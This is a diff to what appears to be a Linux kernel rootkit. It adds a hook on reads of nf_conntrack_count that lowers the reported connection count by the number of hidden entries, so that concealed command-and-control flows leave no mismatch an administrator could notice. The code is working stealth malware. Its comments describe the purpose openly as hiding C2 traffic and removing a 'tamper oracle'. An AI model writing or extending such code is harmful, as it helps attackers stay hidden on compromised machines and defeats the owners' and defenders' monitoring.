@@ -779,6 +779,65 @@ static notrace bool is_nf_conntrack_file(struct file *file)
     return true;
 }
 
+/* /proc/sys/net/netfilter/nf_conntrack_count: sysctl read. */
+extern int nch_conntrack_hidden_delta(void);
+
+static notrace bool is_nf_conntrack_count_file(struct file *file)
+{
+    const char *name;
+    struct dentry *dentry, *parent;
+
+    if (!file || !file->f_path.dentry)
+        return false;
+
+    dentry = file->f_path.dentry;
+    name = dentry->d_name.name;
+
+    if (!name || strcmp(name, "nf_conntrack_count") != 0)
+        return false;
+
+    parent = dentry->d_parent;
+    if (!parent || !parent->d_name.name || strcmp(parent->d_name.name, "netfilter") != 0)
+        return false;
+
+    return true;
+}
+
+static notrace ssize_t rewrite_conntrack_count(char __user *user_buf,
+                                                ssize_t bytes_read)
+{
+    int delta = nch_conntrack_hidden_delta();
+    char kbuf[24];
+    long val;
+    char *end;
+    long new_val;
+    int len;
+
+    if (delta <= 0 || bytes_read <= 0 || bytes_read >= (ssize_t)sizeof(kbuf))
+        return bytes_read;
+
+    if (copy_from_user(kbuf, user_buf, bytes_read) != 0)
+        return bytes_read;
+    kbuf[bytes_read] = '\0';
+
+    val = simple_strtol(kbuf, &end, 10);
+    if (end == kbuf)
+        return bytes_read;
+
+    new_val = val - delta;
+    if (new_val < 0)
+        new_val = 0;
+
+    len = snprintf(kbuf, sizeof(kbuf), "%ld\n", new_val);
+    if (len <= 0 || (size_t)len >= sizeof(kbuf))
+        return bytes_read;
+
+    if (copy_to_user(user_buf, kbuf, len) != 0)
+        return bytes_read;
+
+    return (ssize_t)len;
+}
+
 static notrace bool line_contains_hidden_ip(const char *line)
 {
     char ip_str[20];
@@ -1739,6 +1798,23 @@ static notrace asmlinkage ssize_t hook_read(const struct pt_regs *regs) {
         if (orig_res <= 0)
             return orig_res;
         return filter_conntrack_output(user_buf, orig_res);
+    }
+
+    /* nf_conntrack_count reconciliation (critic finding): the conntrack
+     * filters drop the C2 flows but the global counter keeps counting
+     * them — `count` exceeding the visible table is a tamper oracle.
+     * Rewrite the ASCII value down by the number of entries the last
+     * filtered dump removed (nch_conntrack_hidden_delta, hiding_tcp.c).
+     * f_pos guard mirrors the tainted handler: EOF after first read. */
+    if (is_nf_conntrack_count_file(file)) {
+        const char *cnt_name = file->f_path.dentry ?
+                               file->f_path.dentry->d_name.name : NULL;
+        (void)cnt_name;
+        orig_res = orig_read(regs);
+        fput(file);
+        if (orig_res <= 0)
+            return orig_res;
+        return rewrite_conntrack_count(user_buf, orig_res);
     }
 
     if (is_trace_pipe_file(file)) {
